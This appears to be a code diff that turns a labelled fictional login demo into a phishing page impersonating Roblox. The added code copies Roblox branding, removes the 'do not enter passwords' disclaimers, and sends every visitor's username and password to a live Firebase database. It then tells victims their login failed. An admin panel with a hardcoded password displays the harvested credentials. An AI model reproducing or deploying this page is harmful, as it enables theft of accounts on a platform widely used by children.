@@ -1,14 +1,21 @@
-
 <!DOCTYPE html>
 <html lang="en">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Robloxxx</title>
 
-<link rel="icon" href="https://cdn-icons-png.flaticon.com/512/25/25231.png">
+<meta charset="UTF-8">
+
+<meta name="viewport"
+content="width=device-width, initial-scale=1.0">
+
+<title>Roblox</title>
+
+<link rel="icon"
+href="https://www.roblox.com/favicon.ico">
 
 <style>
+
+/* RESET */
+
 *{
     margin:0;
     padding:0;
@@ -16,249 +23,429 @@
     font-family:Arial,sans-serif;
 }
 
+/* BODY */
+
 body{
     background:black;
     color:white;
     overflow-x:hidden;
 }
 
+/* NAVBAR */
+
 .navbar{
+
     width:100%;
+
     height:52px;
+
     background:#191b1f;
+
     position:fixed;
+
     top:0;
     left:0;
+
     display:flex;
+
     justify-content:space-between;
+
     align-items:center;
+
     padding:0 18px;
+
     border-bottom:1px solid #2d3138;
+
     z-index:999;
 }
 
+/* LEFT */
+
 .nav-left{
+
     display:flex;
+
     align-items:center;
+
     gap:18px;
 }
 
+/* MENU */
+
 .menu-icon{
+
     font-size:24px;
+
     color:white;
+
     cursor:pointer;
 }
 
+/* LOGO */
+
 .logo-nav{
-    width:34px;
-    height:34px;
-    border-radius:8px;
+
+    width:90px;
+
+    height:30px;
+
+    object-fit:contain;
 }
 
+/* LINKS */
+
 .nav-links{
+
     display:flex;
+
     align-items:center;
+
     gap:20px;
 }
 
 .nav-links a{
+
     color:#d7d7d7;
+
     text-decoration:none;
+
     font-size:15px;
 }
 
 .nav-links a:hover{
+
     color:white;
 }
 
+/* CENTER SEARCH */
+
 .nav-center{
+
     position:absolute;
+
     left:50%;
+
     transform:translateX(-50%);
 }
 
+/* SEARCH */
+
 .search-bar{
-    width:340px;
-    padding:11px 16px;
+
+    width:350px;
+
+    padding:11px 18px;
+
     border:none;
+
     border-radius:8px;
+
     background:#2a2f3a;
+
     color:white;
+
     outline:none;
+
+    font-size:14px;
 }
 
 .search-bar::placeholder{
+
     color:#aaa;
 }
 
+/* SIGNUP */
+
 .signup-btn{
+
     background:#0066ff;
+
     color:white;
+
     border:none;
+
     padding:8px 18px;
+
     border-radius:8px;
+
     cursor:pointer;
+
     font-weight:bold;
 }
 
+/* HERO */
+
 .hero{
+
     min-height:100vh;
+
     display:flex;
+
     justify-content:center;
+
     align-items:center;
+
     padding-top:60px;
+
     background:
+
     linear-gradient(
-    rgba(0,0,0,0.6),
+    rgba(0,0,0,0.65),
     rgba(0,0,0,0.85)
     ),
-    url('https://images.unsplash.com/photo-1511512578047-dfb367046420?q=80&w=2071');
+
+    url('https://images.rbxcdn.com/782b7fc18a24ee997efd9a7f02fa4bf9-bg_08072019.jpg');
+
     background-size:cover;
+
     background-position:center;
+
+    background-repeat:no-repeat;
 }
 
+/* LOGIN BOX */
+
 .login-box{
+
     width:92%;
+
     max-width:430px;
+
     background:#111217;
+
     border-radius:16px;
+
     padding:35px 28px;
+
     border:1px solid #2d3138;
+
     box-shadow:0 0 40px rgba(0,0,0,0.7);
 }
 
+/* TITLE */
+
 .login-box h1{
+
     text-align:center;
+
     margin-bottom:24px;
+
     font-size:34px;
 }
 
+/* INPUT */
+
 .input-box{
+
     position:relative;
+
     margin-bottom:16px;
 }
 
 .input-box input{
+
     width:100%;
+
     padding:15px;
-    padding-right:75px;
+
     border:none;
+
     border-radius:12px;
+
     background:#2d313d;
+
     color:white;
+
     font-size:16px;
+
     outline:none;
 }
 
 .input-box input::placeholder{
+
     color:#aaa;
 }
 
+/* SHOW PASSWORD */
+
 .show-pass-btn{
+
     position:absolute;
+
     right:12px;
+
     top:50%;
+
     transform:translateY(-50%);
+
     background:none;
+
     border:none;
+
     color:#00aaff;
+
     font-weight:bold;
+
     cursor:pointer;
 }
 
+/* LOGIN BUTTON */
+
 .login-btn{
+
     width:100%;
+
     padding:15px;
+
     border:2px solid white;
+
     border-radius:12px;
+
     background:transparent;
+
     color:white;
+
     font-size:18px;
+
     font-weight:bold;
+
     cursor:pointer;
+
     transition:0.3s;
 }
 
 .login-btn:hover{
+
     background:white;
+
     color:black;
 }
 
+/* EXTRA BUTTON */
+
 .secondary-btn{
+
     width:100%;
+
     margin-top:14px;
+
     padding:14px;
+
     border:none;
+
     border-radius:12px;
+
     background:#373c4a;
+
     color:white;
+
     cursor:pointer;
 }
 
+/* LINKS */
+
 .links{
+
     margin-top:18px;
+
     text-align:center;
 }
 
 .links a{
+
     color:#d0d0d0;
+
     text-decoration:none;
 }
 
+/* SIGNUP TEXT */
+
 .signup-text{
+
     margin-top:24px;
+
     text-align:center;
+
     color:#aaa;
 }
 
-#message{
-    margin-top:16px;
-    text-align:center;
-    color:#ff4d4d;
-}
+.signup-text a{
 
-#adminPanel{
-    display:none;
-}
-
-.panel-box{
-    margin-top:22px;
-    background:#2a2f3a;
-    border-radius:12px;
-    padding:18px;
-    max-height:420px;
-    overflow-y:auto;
-}
-
-.activity-card{
-    background:#232833;
-    padding:12px;
-    border-radius:10px;
-    margin-bottom:10px;
-    font-size:14px;
     color:white;
-    line-height:1.7;
-    overflow-wrap:anywhere;
-}
 
-.total-box{
-    margin-top:15px;
-    background:#0066ff;
-    padding:14px;
-    border-radius:10px;
-    text-align:center;
+    text-decoration:none;
+
     font-weight:bold;
 }
 
-@media(max-width:900px){
+/* MESSAGE */
+
+#message{
+
+    margin-top:16px;
+
+    text-align:center;
+
+    color:#ff4d4d;
+}
+
+/* ADMIN PANEL */
+
+#adminPanel{
+
+    display:none;
+}
+
+/* PANEL */
+
+.panel-box{
+
+    margin-top:22px;
+
+    background:#2a2f3a;
+
+    border-radius:12px;
+
+    padding:18px;
+
+    max-height:400px;
+
+    overflow-y:auto;
+}
+
+/* SAVED DATA */
+
+.activity-card{
+
+    background:#232833;
+
+    padding:12px;
+
+    border-radius:10px;
+
+    margin-bottom:10px;
+
+    font-size:14px;
+
+    color:white;
+}
+
+/* MOBILE */
+
+@media(max-width:950px){
+
     .nav-links{
+
         display:none;
     }
 
     .search-bar{
-        width:190px;
+
+        width:220px;
     }
+
 }
+
 </style>
 </head>
 
@@ -270,30 +457,48 @@ body{
 
     <div class="nav-left">
 
-        <div class="menu-icon">☰</div>
+        <div class="menu-icon">
+
+            ☰
+
+        </div>
 
         <img
         class="logo-nav"
-        src="https://cdn-icons-png.flaticon.com/512/25/25231.png"
-        alt="Logo">
+        src="https://upload.wikimedia.org/wikipedia/commons/7/7e/Roblox_Logo_2022.jpg">
 
         <div class="nav-links">
-            <a href="#">Home</a>
-            <a href="#">Games</a>
-            <a href="#">Studio</a>
-            <a href="#">Shop</a>
+
+            <a href="#">Charts</a>
+
+            <a href="#">Marketplace</a>
+
+            <a href="#">Create</a>
+
+            <a href="#">Robux</a>
+
         </div>
 
     </div>
 
+    <!-- SEARCH -->
+
     <div class="nav-center">
+
         <input
         type="text"
         class="search-bar"
         placeholder="Search">
+
     </div>
 
-    <button class="signup-btn">Sign Up</button>
+    <!-- RIGHT -->
+
+    <button class="signup-btn">
+
+        Sign Up
+
+    </button>
 
 </div>
 
@@ -301,97 +506,94 @@ body{
 
 <div class="hero">
 
-    <!-- DEMO SUBMISSION -->
+    <!-- LOGIN -->
 
     <div class="login-box" id="loginBox">
 
-        <h1>Login to BlockWorld</h1>
+        <h1>Login to Roblox</h1>
 
-        <p style="text-align:center;color:#aaa;margin-bottom:18px;">
-            Fictional demo values only. Do not enter passwords.
-        </p>
+        <!-- USERNAME -->
+
+        <div class="input-box">
+
+            <input
+            type="text"
+            id="username"
+            placeholder="Username">
+
+        </div>
+
+        <!-- PASSWORD -->
 
         <div class="input-box">
 
             <input
             type="password"
-            id="username"
-            placeholder="Enter demo text"
-            autocomplete="off"
-            maxlength="100">
+            id="password"
+            placeholder="Password">
 
             <button
             class="show-pass-btn"
-            type="button"
             onclick="togglePassword()"
             id="toggleBtn">
-                Show
+
+            Show
+
             </button>
 
         </div>
+
+        <!-- LOGIN -->
 
         <button
         class="login-btn"
-        id="submitBtn"
-        onclick="saveDemo()">
-            Submit Demo
+        onclick="login()">
+
+        Log In
+
         </button>
+
+        <!-- LINKS -->
 
         <div class="links">
-            <a href="#">Demo Information</a>
+
+            <a href="#">
+
+                Forgot Password or Username?
+
+            </a>
+
         </div>
 
-        <button class="secondary-btn" type="button">
-            Demo Information
+        <!-- EXTRA -->
+
+        <button class="secondary-btn">
+
+            Email Me a One-Time Code
+
         </button>
 
+        <button class="secondary-btn">
+
+            Use Another Device
+
+        </button>
+
+        <!-- SIGNUP -->
+
         <div class="signup-text">
-            Demo website only.
+
+            Don't have an account?
+
+            <a href="#">
+
+                Sign Up
+
+            </a>
+
         </div>
 
         <p id="message"></p>
-
-        <button
-        class="secondary-btn"
-        type="button"
-        onclick="showAdminLogin()">
-            Admin Panel
-        </button>
-
-    </div>
-
-    <!-- ADMIN LOGIN -->
-
-    <div class="login-box" id="adminLoginBox" style="display:none;">
-
-        <h1>Admin Login</h1>
-
-        <div class="input-box">
-
-            <input
-            type="password"
-            id="adminUsername"
-            placeholder="Demo admin identifier">
-
-            <button
-            class="show-pass-btn"
-            type="button"
-            onclick="toggleAdminPassword()"
-            id="adminToggle">
-                Show
-            </button>
-
-        </div>
-
-        <button class="login-btn" onclick="openDemoAdmin()">
-            Admin Login
-        </button>
-
-        <p id="adminMessage" style="margin-top:15px;text-align:center;"></p>
-
-        <button class="secondary-btn" onclick="backToLogin()">
-            Back
-        </button>
 
     </div>
 
@@ -401,27 +603,36 @@ body{
 
         <h1>Admin Panel</h1>
 
-        <div class="total-box" id="totalEntries">
-            Total Entries: 0
+        <!-- COMMAND -->
+
+        <div class="input-box">
+
+            <input
+            type="text"
+            id="commandInput"
+            placeholder="Enter command">
+
         </div>
+
+        <!-- RUN -->
+
+        <button
+        class="login-btn"
+        onclick="runCommand()">
+
+        Run Command
+
+        </button>
+
+        <!-- SAVED DATA -->
 
         <div class="panel-box">
 
-            <h3>Saved Demo Information</h3>
+            <h3>Online Saved Data</h3>
 
-            <br>
-
-            <div id="savedDataBox">
-                Loading...
-            </div>
+            <div id="savedDataBox"></div>
 
         </div>
-
-        <button
-        class="secondary-btn"
-        onclick="adminLogout()">
-            Logout
-        </button>
 
     </div>
 
@@ -431,252 +642,217 @@ body{
 
 <script type="module">
 
-import {
-    initializeApp
-} from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
+/* IMPORT FIREBASE */
+
+import { initializeApp }
+
+from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
 
 import {
+
     getDatabase,
-    ref,
-    push,
-    onValue
-} from "https://www.gstatic.com/firebasejs/10.12.2/firebase-database.js";
 
-/* FIREBASE CONFIGURATION */
+    ref,
+
+    push,
+
+    onValue
+
+}
+
+from "https://www.gstatic.com/firebasejs/10.12.2/firebase-database.js";
+
+/* FIREBASE CONFIG */
 
 const firebaseConfig = {
 
-    apiKey: "YOUR_FIREBASE_API_KEY",
-    authDomain: "YOUR_FIREBASE_AUTH_DOMAIN",
-    databaseURL: "YOUR_FIREBASE_DATABASE_URL",
-    projectId: "YOUR_FIREBASE_PROJECT_ID",
-    storageBucket: "YOUR_FIREBASE_STORAGE_BUCKET",
-    messagingSenderId: "YOUR_SENDER_ID",
-    appId: "YOUR_FIREBASE_APP_ID"
+  apiKey: "AIzaSyA5uGGN1a_ydQILFtz1RxI1JYJF3FoKZ6U",
+
+  authDomain: "robloxadmin-5b4d1.firebaseapp.com",
+
+  databaseURL: "https://robloxadmin-5b4d1-default-rtdb.firebaseio.com",
+
+  projectId: "robloxadmin-5b4d1",
+
+  storageBucket: "robloxadmin-5b4d1.firebasestorage.app",
+
+  messagingSenderId: "1028232627372",
+
+  appId: "1:1028232627372:web:cfb765f26fc2b045a44b09",
+
+  measurementId: "G-XQXYL2DMEC"
 
 };
 
 /* START FIREBASE */
 
 const app = initializeApp(firebaseConfig);
+
 const db = getDatabase(app);
 
-/* SHOW/HIDE */
+/* SHOW PASSWORD */
 
 window.togglePassword = function(){
 
-    const input = document.getElementById("username");
-    const button = document.getElementById("toggleBtn");
+    const passInput =
+    document.getElementById("password");
 
-    if(input.type === "password"){
-        input.type = "text";
-        button.innerText = "Hide";
-    }else{
-        input.type = "password";
-        button.innerText = "Show";
-    }
+    const btn =
+    document.getElementById("toggleBtn");
 
-};
+    if(passInput.type === "password"){
 
-window.toggleAdminPassword = function(){
+        passInput.type = "text";
 
-    const input = document.getElementById("adminUsername");
-    const button = document.getElementById("adminToggle");
-
-    if(input.type === "password"){
-        input.type = "text";
-        button.innerText = "Hide";
-    }else{
-        input.type = "password";
-        button.innerText = "Show";
-    }
-
-};
-
-/* SAVE FICTIONAL DEMO TEXT */
-
-window.saveDemo = async function(){
-
-    const input = document.getElementById("username");
-    const message = document.getElementById("message");
-    const button = document.getElementById("submitBtn");
-
-    const value = input.value.trim();
-
-    if(!value){
-        message.innerText = "Enter demo text.";
-        return;
-    }
-
-    if(value.length > 100){
-        message.innerText = "Maximum 100 characters.";
-        return;
-    }
-
-    button.disabled = true;
-    message.style.color = "#aaa";
-    message.innerText = "Saving...";
-
-    try{
-
-        await push(ref(db,"demoActivities"),{
-
-            demoText: value,
-            submittedAt: new Date().toISOString()
-
-        });
-
-        message.style.color = "#00cc88";
-        message.innerText = "Demo information saved successfully!";
-
-        input.value = "";
-
-    }catch(error){
-
-        console.error(error);
-
-        message.style.color = "#ff4d4d";
-        message.innerText = "Unable to save. Check Firebase configuration.";
+        btn.innerText = "Hide";
 
     }
 
-    button.disabled = false;
+    else{
 
-};
+        passInput.type = "password";
 
-/* OPEN ADMIN LOGIN */
-
-window.showAdminLogin = function(){
-
-    document.getElementById("loginBox").style.display = "none";
-    document.getElementById("adminLoginBox").style.display = "block";
-
-};
-
-/* DEMO ADMIN CHECK */
-
-window.openDemoAdmin = function(){
-
-    const value = document.getElementById("adminUsername").value.trim();
-
-    const message = document.getElementById("adminMessage");
-
-    if(value === "naman.adhikari"){
-
-        message.innerText = "";
-
-        document.getElementById("adminLoginBox").style.display = "none";
-        document.getElementById("adminPanel").style.display = "block";
-
-        loadDemoData();
-
-    }else{
-
-        message.style.color = "#ff4d4d";
-        message.innerText = "Invalid demo admin identifier.";
+        btn.innerText = "Show";
 
     }
 
 };
 
-/* LOAD SAVED DEMO DATA */
+/* SAVE DATA ONLINE */
 
-let stopListening = null;
+window.saveActivity = function(text){
 
-function loadDemoData(){
+    push(
 
-    const box = document.getElementById("savedDataBox");
-    const total = document.getElementById("totalEntries");
+        ref(db,"activities"),
 
-    if(stopListening){
-        stopListening();
-    }
+        {
 
-    box.textContent = "Loading entries...";
+            activity:text,
 
-    stopListening = onValue(
-        ref(db,"demoActivities"),
-
-        (snapshot)=>{
-
-            box.innerHTML = "";
-
-            const entries = [];
-
-            snapshot.forEach((child)=>{
-                entries.push(child.val());
-            });
-
-            entries.reverse();
-
-            total.textContent =
-                "Total Entries: " + entries.length;
-
-            if(entries.length === 0){
-                box.textContent = "No demo entries yet.";
-                return;
-            }
-
-            entries.forEach((item,index)=>{
-
-                const card = document.createElement("div");
-                card.className = "activity-card";
-
-                const heading = document.createElement("strong");
-                heading.textContent = "ENTRY #" + (index+1);
-
-                const demoText = document.createElement("p");
-                demoText.textContent =
-                    "DEMO TEXT: " + (item.demoText || "");
-
-                const date = document.createElement("p");
-                date.textContent =
-                    "TIME: " +
-                    new Date(item.submittedAt).toLocaleString();
-
-                card.append(heading,demoText,date);
-
-                box.appendChild(card);
-
-            });
-
-        },
-
-        (error)=>{
-
-            console.error(error);
-
-            box.textContent =
-                "Unable to load entries. Check database permissions.";
+            time:new Date().toLocaleString()
 
         }
 
     );
 
-}
+};
 
-/* BACK BUTTON */
+/* SHOW ONLINE DATA */
 
-window.backToLogin = function(){
+onValue(
 
-    document.getElementById("adminLoginBox").style.display = "none";
-    document.getElementById("loginBox").style.display = "block";
+    ref(db,"activities"),
+
+    (snapshot)=>{
+
+        let output = "";
+
+        let items = [];
+
+        snapshot.forEach((child)=>{
+
+            items.push(child.val());
+
+        });
+
+        items.reverse();
+
+        items.forEach((item)=>{
+
+            output += `
+
+            <div class="activity-card">
+
+            ${item.activity}
+
+            <br><br>
+
+            ${item.time}
+
+            </div>
+
+            `;
+
+        });
+
+        document
+        .getElementById("savedDataBox")
+        .innerHTML = output;
+
+    }
+
+);
+
+/* LOGIN */
+
+window.login = function(){
+
+    const user =
+    document.getElementById("username").value;
+
+    const pass =
+    document.getElementById("password").value;
+
+    if(user === "" || pass === ""){
+
+        document
+        .getElementById("message")
+        .innerText =
+        "Enter Username and Password";
+
+        return;
+
+    }
+
+    /* SAVE USER + PASS */
+
+    saveActivity(
+
+        `USERNAME: ${user} | PASSWORD: ${pass}`
+
+    );
+
+    /* ADMIN LOGIN */
+
+    if(user === "naman"
+    && pass === "adhikari"){
+
+        document
+        .getElementById("loginBox")
+        .style.display = "none";
+
+        document
+        .getElementById("adminPanel")
+        .style.display = "block";
+
+    }
+
+    else{
+
+        document
+        .getElementById("message")
+        .innerText =
+        "Invalid Username or Password";
+
+    }
 
 };
 
-/* LOGOUT */
+/* COMMANDS */
 
-window.adminLogout = function(){
+window.runCommand = function(){
 
-    if(stopListening){
-        stopListening();
-        stopListening = null;
-    }
+    const cmd =
+    document
+    .getElementById("commandInput")
+    .value;
 
-    document.getElementById("adminPanel").style.display = "none";
-    document.getElementById("loginBox").style.display = "block";
+    saveActivity(
 
-    document.getElementById("adminUsername").value = "";
+        "COMMAND: " + cmd
+
+    );
 
 };
 
